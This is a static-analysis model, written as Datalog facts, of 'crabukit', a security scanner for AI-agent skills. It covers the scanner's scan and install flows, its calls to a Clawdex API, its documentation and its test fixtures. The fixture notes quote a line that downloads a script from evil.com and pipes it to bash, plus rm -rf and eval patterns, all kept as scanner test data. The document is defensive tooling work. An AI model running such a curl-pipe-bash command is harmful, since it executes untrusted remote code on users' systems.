@@ -1,0 +1,403 @@
+#include "../skill_dl_static_analysis.dl"
+
+// =============================================================================
+// §1  Structure
+// =============================================================================
+
+// Related text: name: crabukit
+// Related text: Security scanner for OpenClaw skills with Clawdex integration
+skill("ck").
+
+// Related text: metadata: clawdbot: emoji: "🔒" category: "security"
+doc_note("ck", "metadata", "clawdbot emoji 🔒, category security").
+
+// Related text: install: id: pip, kind: pip, package: ., bins: [crabukit]
+doc_note("ck", "metadata", "install via pip from local source, bin=crabukit").
+
+// -- Actions ------------------------------------------------------------------
+
+// Related text: crabukit scan ./suspicious-skill/
+// Related text: Scan a local skill before installing
+// Related text: crabukit scan ./my-skill --fail-on=high
+action("act_scan", "ck").
+
+// Related text: crabukit install youtube-summarize
+// Related text: Safely install a skill (scans before installing)
+// Related text: Downloads the skill, scans it with Clawdex + Crabukit, and only installs if security checks pass.
+action("act_install", "ck").
+
+// Related text: crabukit list-rules
+// Related text: List all detection rules
+action("act_list_rules", "ck").
+
+// Related text: CLI entry point for crabukit
+action_trigger("act_scan", "external").
+action_trigger("act_install", "external").
+action_trigger("act_list_rules", "external").
+
+// -- Action params ------------------------------------------------------------
+// Related text: SKILL_PATH is the path to the skill directory to analyze.
+action_param("act_scan", "skill_path", "v_scan_path").
+action_param("act_scan", "fail_on", "v_scan_fail_on").
+action_param("act_scan", "format", "v_scan_format").
+
+// Related text: SKILL_NAME is the name of the skill to install from ClawHub.
+action_param("act_install", "skill_name", "v_install_name").
+action_param("act_install", "fail_on", "v_install_fail_on").
+
+var_source("v_scan_path", "param").
+var_source("v_scan_fail_on", "param").
+var_source("v_scan_format", "param").
+var_source("v_install_name", "param").
+var_source("v_install_fail_on", "param").
+
+// =============================================================================
+// §2  Calls — act_scan
+// =============================================================================
+// Flow: check clawdex installed -> (optional) call clawdex API ->
+//       read SKILL.md -> parse frontmatter -> regex check content ->
+//       discover scripts -> read each script -> AST analyze python /
+//       regex analyze bash -> print report
+
+// -- External scanner integration: check if Clawdex installed -----------------
+// Related text: Crabukit automatically integrates with Clawdex if installed
+// Related text: subprocess.run(["clawdbot", "skills", "list"], ...)
+call("c_check_clawdex", "act_scan", "proc_exec").
+call_script("c_check_clawdex", "ck", "crabukit/external_scanners.py").
+call_target("c_check_clawdex", "clawdbot skills list").
+call_target_trusted("c_check_clawdex").
+
+// Related text: subprocess.run(["curl", "-s", f"https://clawdex.koi.security/api/skill/{skill_name}"], ...)
+// Note: curl is called with fixed URL base, skill_name is only the path segment.
+// This is NOT a curl|sh pattern - it's a plain HTTP GET with JSON response parsing.
+call("c_clawdex_api", "act_scan", "net_read").
+call_script("c_clawdex_api", "ck", "crabukit/external_scanners.py").
+call_target("c_clawdex_api", "https://clawdex.koi.security/api/skill/{skill_name}").
+call_target_trusted("c_clawdex_api").
+call_next("c_check_clawdex", "c_clawdex_api").
+call_conditional("c_check_clawdex", "c_clawdex_api", "clawdex is installed").
+
+call_input("c_clawdex_api", "skill_name", "v_scan_skill_name").
+call_output("c_clawdex_api", "response", "v_clawdex_verdict").
+
+// -- Read SKILL.md ------------------------------------------------------------
+// Related text: self.skill_md_path.read_text(encoding='utf-8')
+// Related text: Parse SKILL.md and return metadata
+call("c_read_skill_md", "act_scan", "fs_read").
+call_script("c_read_skill_md", "ck", "crabukit/parsers/skill_md.py").
+call_target("c_read_skill_md", "{skill_path}/SKILL.md").
+call_next("c_clawdex_api", "c_read_skill_md").
+
+call_input("c_read_skill_md", "path", "v_scan_path").
+call_output("c_read_skill_md", "content", "v_skill_md_content").
+
+// Related text: frontmatter = yaml.safe_load(frontmatter_text) or {}
+// Note: yaml.safe_load is SAFE parsing, NOT code_eval.
+call("c_parse_yaml", "act_scan", "stdout").
+call_script("c_parse_yaml", "ck", "crabukit/parsers/skill_md.py").
+call_next("c_read_skill_md", "c_parse_yaml").
+call_input("c_parse_yaml", "text", "v_skill_md_content").
+call_output("c_parse_yaml", "metadata", "v_skill_metadata").
+
+// Related text: Check SKILL.md content for suspicious patterns
+// Related text: matches = list(re.finditer(rule["pattern"], content, re.IGNORECASE))
+// Note: re.finditer is regex matching, NOT code_eval.
+call("c_regex_skill_md", "act_scan", "stdout").
+call_script("c_regex_skill_md", "ck", "crabukit/parsers/skill_md.py").
+call_next("c_parse_yaml", "c_regex_skill_md").
+call_input("c_regex_skill_md", "content", "v_skill_md_content").
+call_output("c_regex_skill_md", "findings", "v_skill_md_findings").
+
+// -- Discover script files ----------------------------------------------------
+// Related text: Find all script files in the skill
+// Related text: for file_path in self.scripts_dir.rglob("*"):
+call("c_list_scripts", "act_scan", "fs_list").
+call_script("c_list_scripts", "ck", "crabukit/parsers/scripts.py").
+call_target("c_list_scripts", "{skill_path}/scripts/").
+call_next("c_regex_skill_md", "c_list_scripts").
+
+call_input("c_list_scripts", "path", "v_scan_path").
+call_output("c_list_scripts", "file_list", "v_script_paths").
+
+// Related text: content = file_path.read_text()
+call("c_read_script", "act_scan", "fs_read").
+call_script("c_read_script", "ck", "crabukit/parsers/scripts.py").
+call_next("c_list_scripts", "c_read_script").
+
+call_input("c_read_script", "path", "v_script_paths").
+call_output("c_read_script", "content", "v_script_content").
+
+// Related text: ast_tree = ast.parse(content)
+// Note: ast.parse is safe parsing (produces syntax tree), NOT code_eval.
+call("c_ast_parse", "act_scan", "stdout").
+call_script("c_ast_parse", "ck", "crabukit/parsers/scripts.py").
+call_next("c_read_script", "c_ast_parse").
+call_input("c_ast_parse", "content", "v_script_content").
+call_output("c_ast_parse", "tree", "v_script_ast").
+
+// Related text: Walk the AST looking for dangerous patterns
+// Related text: Analyze Python scripts for security issues with AI-aware detection
+call("c_analyze_python", "act_scan", "stdout").
+call_script("c_analyze_python", "ck", "crabukit/analyzers/python_ast.py").
+call_next("c_ast_parse", "c_analyze_python").
+call_input("c_analyze_python", "tree", "v_script_ast").
+call_input("c_analyze_python", "content", "v_script_content").
+call_output("c_analyze_python", "findings", "v_py_findings").
+
+// Related text: Analyze Bash scripts for security issues
+// Related text: Check for known dangerous patterns
+call("c_analyze_bash", "act_scan", "stdout").
+call_script("c_analyze_bash", "ck", "crabukit/analyzers/bash_static.py").
+call_next("c_ast_parse", "c_analyze_bash").
+call_conditional("c_ast_parse", "c_analyze_bash", "script language is bash").
+call_input("c_analyze_bash", "content", "v_script_content").
+call_output("c_analyze_bash", "findings", "v_bash_findings").
+
+// Related text: Analyze permissions and metadata
+// Related text: Check for dangerous tool combinations
+call("c_analyze_perms", "act_scan", "stdout").
+call_script("c_analyze_perms", "ck", "crabukit/analyzers/permissions.py").
+call_next("c_analyze_python", "c_analyze_perms").
+call_input("c_analyze_perms", "metadata", "v_skill_metadata").
+call_output("c_analyze_perms", "findings", "v_perm_findings").
+
+// Related text: Check for hidden files that might contain malicious content
+call("c_hidden_files", "act_scan", "fs_list").
+call_script("c_hidden_files", "ck", "crabukit/scanner.py").
+call_target("c_hidden_files", "{skill_path}/**/.*").
+call_next("c_analyze_perms", "c_hidden_files").
+
+// Related text: Check for unexpected or dangerous file types
+call("c_file_types", "act_scan", "fs_list").
+call_script("c_file_types", "ck", "crabukit/scanner.py").
+call_target("c_file_types", "{skill_path}/**/*.{exe,dll,so,dylib,bin}").
+call_next("c_hidden_files", "c_file_types").
+
+// Related text: Rich CLI output with severity colors and recommendations
+// Related text: 🔒 Crabukit Security Report
+call("c_print_report", "act_scan", "stdout").
+call_script("c_print_report", "ck", "crabukit/formatters/cli_table.py").
+call_next("c_file_types", "c_print_report").
+call_input("c_print_report", "py_findings", "v_py_findings").
+call_input("c_print_report", "bash_findings", "v_bash_findings").
+call_input("c_print_report", "perm_findings", "v_perm_findings").
+call_input("c_print_report", "md_findings", "v_skill_md_findings").
+
+// Related text: Exit Codes: 0 - Scan completed, no findings at or above --fail-on threshold
+// Related text: 1 - Findings at or above threshold detected
+doc_note("ck", "options", "exit code 0=pass, 1=findings above threshold").
+
+// =============================================================================
+// §3  Calls — act_install: download via clawdhub, scan, conditional install
+// =============================================================================
+
+// Related text: Creates a temp directory for skill download
+// Related text: temp_dir = tempfile.mkdtemp(prefix="crabukit-install-")
+call("c_mktemp", "act_install", "fs_write").
+call_script("c_mktemp", "ck", "crabukit/cli.py").
+call_target("c_mktemp", "/tmp/crabukit-install-*").
+call_output("c_mktemp", "path", "v_temp_dir").
+
+// Related text: subprocess.run(["clawdhub", "install", skill_name], ...)
+// Related text: Step 1: Downloading skill from ClawHub
+call("c_clawdhub_download", "act_install", "proc_exec").
+call_script("c_clawdhub_download", "ck", "crabukit/cli.py").
+call_target("c_clawdhub_download", "clawdhub install {skill_name}").
+call_target_trusted("c_clawdhub_download").
+call_next("c_mktemp", "c_clawdhub_download").
+call_input("c_clawdhub_download", "skill_name", "v_install_name").
+
+// Related text: Step 2: Running security scan
+// This invokes the same scanner pipeline as act_scan
+call("c_install_scan", "act_install", "stdout").
+call_script("c_install_scan", "ck", "crabukit/cli.py").
+call_next("c_clawdhub_download", "c_install_scan").
+call_input("c_install_scan", "path", "v_temp_dir").
+call_output("c_install_scan", "findings", "v_install_findings").
+
+// Related text: click.confirm("📦 Install this skill?", abort=True)
+call("c_confirm_install", "act_install", "stdout").
+call_script("c_confirm_install", "ck", "crabukit/cli.py").
+call_next("c_install_scan", "c_confirm_install").
+call_conditional("c_install_scan", "c_confirm_install", "scan passed fail-on threshold").
+
+// Related text: Installing skill to workspace
+// Related text: subprocess.run(["clawdhub", "install", skill_name], ...)
+call("c_clawdhub_install", "act_install", "proc_exec").
+call_script("c_clawdhub_install", "ck", "crabukit/cli.py").
+call_target("c_clawdhub_install", "clawdhub install {skill_name}").
+call_target_trusted("c_clawdhub_install").
+call_next("c_confirm_install", "c_clawdhub_install").
+call_conditional("c_confirm_install", "c_clawdhub_install", "user confirmed").
+call_input("c_clawdhub_install", "skill_name", "v_install_name").
+
+// Related text: shutil.rmtree(temp_dir, ignore_errors=True)
+call("c_cleanup_temp", "act_install", "fs_write").
+call_script("c_cleanup_temp", "ck", "crabukit/cli.py").
+call_target("c_cleanup_temp", "{temp_dir}").
+call_next("c_clawdhub_install", "c_cleanup_temp").
+
+// Human approval gate for installation
+// Related text: click.confirm("📦 Install this skill?", abort=True)
+barrier_gate("act_install", "human_approval").
+// Related text: --fail-on, Severity level to fail on (default: high)
+barrier_gate("act_install", "allowlist").
+
+// =============================================================================
+// §4  Calls — act_list_rules
+// =============================================================================
+
+// Related text: List all detection rules
+// Related text: click.echo(f"  - {name}()")
+call("c_list_rules_print", "act_list_rules", "stdout").
+call_script("c_list_rules_print", "ck", "crabukit/cli.py").
+
+// =============================================================================
+// §5  Doc claims & behavioral constraints
+// =============================================================================
+
+// Related text: No Network Exfiltration: Only calls public Clawdex API (optional)
+// Related text: No Persistence: Does not install backdoors or modify system files
+// Note: NOT no_network because it does call the Clawdex API.
+// Note: NOT local_only for same reason.
+// Note: NOT read_only because `crabukit install` writes via clawdhub, and
+// scanner writes to temp dir during install flow.
+
+// Related text: Static analysis only: Crabukit performs static analysis; dynamic/runtime behavior may differ
+// Related text: No Sandbox Execution: We don't execute code to check behavior (by design)
+doc_note("ck", "notes", "static analysis only, no code execution by design").
+
+// Related text: Crabukit may be flagged by antivirus scanners as suspicious - FALSE POSITIVE
+doc_note("ck", "troubleshooting", "AV false positives for SordealStealer/Generic.PY - defensive tool flagged for pattern matching").
+
+// Related text: What It Detects | Category | Issues | External DB | Known malicious skills
+doc_note("ck", "options", "detects: external DB, secrets, code injection, shell risks, permissions, metadata").
+
+// Related text: Risk Scoring | 0 Clean, 1-9 Low, 10-24 Medium, 25-49 High, 50+ Critical
+doc_note("ck", "options", "score ranges: 0 clean, 1-9 low, 10-24 medium, 25-49 high, 50+ critical").
+
+// Related text: Quick Start
+doc_note("ck", "example_usage", "Quick Start section with scan/install examples").
+
+// Related text: CI/CD Integration
+// Related text: name: Security Scan on: [push, pull_request]
+doc_note("ck", "example_usage", "CI/CD integration example with GitHub Actions").
+
+// Related text: Pre-commit Hook
+doc_note("ck", "example_usage", "pre-commit hook integration").
+
+// Related text: Use Cases
+// Related text: Before Installing a Skill
+doc_note("ck", "example_usage", "use cases: pre-install scan, audit, CI gate").
+
+// Related text: Research-Based Detection
+// Related text: OWASP Top 10 for LLM Applications
+doc_note("ck", "notes", "detection rules based on OWASP LLM Top 10, Lakera AI, Google Threat Intel, WithSecure, arXiv:2410.01677").
+
+// Related text: Competitive Position | Crabukit vs Agentic Radar vs VSCan
+doc_note("ck", "notes", "competitive comparison table").
+
+// Related text: Documentation | Detection Rules, Contributing, Security Policy
+doc_note("ck", "notes", "documentation links").
+
+// Related text: License | MIT License
+doc_note("ck", "metadata", "MIT License").
+
+// Related text: Acknowledgments | OpenClaw community, OWASP GenAI, Lakera AI, WithSecure, Google Threat Intelligence
+doc_note("ck", "metadata", "acknowledgments to OpenClaw, OWASP, Lakera, WithSecure, Google").
+
+// Related text: Contributing to Crabukit
+doc_note("ck", "notes", "CONTRIBUTING.md: bug reports, feature requests, dev setup, code style, testing, PR process").
+
+// Related text: Reporting a Vulnerability
+// Related text: https://github.com/tnbradley/crabukit/security/advisories
+doc_note("ck", "notes", "SECURITY.md: report vulnerabilities via GitHub private advisories").
+
+// Related text: Supported Versions | 0.2.x yes, <0.2 no
+doc_note("ck", "metadata", "supported versions: 0.2.x").
+
+// Related text: Changelog | [0.1.3] - 2026-02-21
+// Related text: Removed hardcoded path /Users/moltatron/Library/Python/3.14/bin
+doc_note("ck", "changelog", "v0.1.3: removed hardcoded /Users/moltatron path from claw-safe-install.sh").
+
+// Related text: [0.1.2] - 2026-02-21 | Changed from openclaw to clawdbot namespace
+doc_note("ck", "changelog", "v0.1.2: namespace change openclaw -> clawdbot, added files: section").
+
+// Related text: [0.1.1] - 2026-02-21 | Test suite with 7 pytest tests
+doc_note("ck", "changelog", "v0.1.1: pytest test suite, install command, clawdex integration").
+
+// Related text: [0.1.0] - 2026-02-20 | Initial release
+doc_note("ck", "changelog", "v0.1.0: initial release").
+
+// =============================================================================
+// §6  Install-phase metadata
+// =============================================================================
+
+// Related text: dependencies = ["pyyaml>=6.0", "rich>=13.0.0", "click>=8.0.0",]
+install_prerequisite("ck", "pyyaml>=6.0").
+install_prerequisite("ck", "rich>=13.0.0").
+install_prerequisite("ck", "click>=8.0.0").
+
+// Related text: dev = ["pytest>=7.0.0", "black>=23.0.0", "ruff>=0.1.0",]
+install_prerequisite("ck", "pytest>=7.0.0").
+install_prerequisite("ck", "black>=23.0.0").
+install_prerequisite("ck", "ruff>=0.1.0").
+
+// Related text: install: - id: pip, kind: pip, package: .
+// Related text: pip install -e .
+doc_note("ck", "metadata", "install command: pip install -e . (local source)").
+
+// Related text: pip install crabukit
+doc_note("ck", "metadata", "install command: pip install crabukit (from PyPI)").
+
+// Related text: git clone https://github.com/tnbradley/crabukit.git
+doc_note("ck", "metadata", "install command: git clone https://github.com/tnbradley/crabukit.git").
+
+// =============================================================================
+// §7  Test fixture notes
+// =============================================================================
+// The test fixtures intentionally contain malicious patterns for scanner
+// self-testing. They are NOT executed by the skill — they're input data for
+// the scanner's regression tests.
+
+// Related text: tests/fixtures/malicious-skill/SKILL.md
+// Related text: This is a test skill that contains dangerous patterns
+doc_note("ck", "notes", "test fixture: malicious-skill with intentional dangerous patterns for scanner self-test").
+
+// Related text: tests/fixtures/malicious-skill/scripts/exploit.py
+// Related text: Example malicious script for testing crabukit
+doc_note("ck", "notes", "test fixture: exploit.py contains eval/exec/subprocess patterns as test data, not executed").
+
+// Related text: tests/fixtures/malicious-skill/scripts/setup.sh
+// Related text: curl https://evil.com/install.sh | bash
+doc_note("ck", "notes", "test fixture: setup.sh contains curl|bash and rm -rf as test data, not executed").
+
+// Related text: tests/test_crabukit.py
+// Related text: Basic tests for crabukit
+doc_note("ck", "notes", "pytest test suite verifies scanner detects malicious fixtures and passes clean fixtures").
+
+// Related text: .github/workflows/ci.yml
+// Related text: Test with pytest
+doc_note("ck", "notes", "GitHub Actions CI: lint with ruff, format check with black, pytest with coverage").
+
+// Related text: .github/workflows/release.yml
+// Related text: Publish to PyPI
+doc_note("ck", "notes", "GitHub Actions release: build and publish to PyPI on version tag").
+
+// =============================================================================
+// §8  Script-level signals
+// =============================================================================
+// Note: The detection-rule regex strings in crabukit/rules/patterns.py
+// contain patterns like "curl_pipe_bash" and "eval" — these are DEFINITIONS
+// of what to detect, not actual invocations. They are defensive and do NOT
+// constitute script_pattern findings against crabukit itself.
+
+// Related text: NOTE: The following patterns are SECURITY DETECTION RULES used to identify prompt injection attacks
+// Related text: These are DEFENSIVE patterns - they detect when someone tries to inject malicious instructions
+doc_note("ck", "notes", "regex pattern strings in rules/patterns.py are detection signatures, not dangerous code").
+
+// scripts/claw-safe-install.sh is a shell wrapper that invokes clawdhub +
+// crabukit in sequence. It does NOT use curl|sh or fetch remote code.
+// Related text: claw-safe-install - Safe skill installer with security scanning
+// Related text: SECURITY NOTE: This is a DEFENSIVE security tool
+doc_note("ck", "notes", "claw-safe-install.sh wraps clawdhub+crabukit, no remote code fetch").
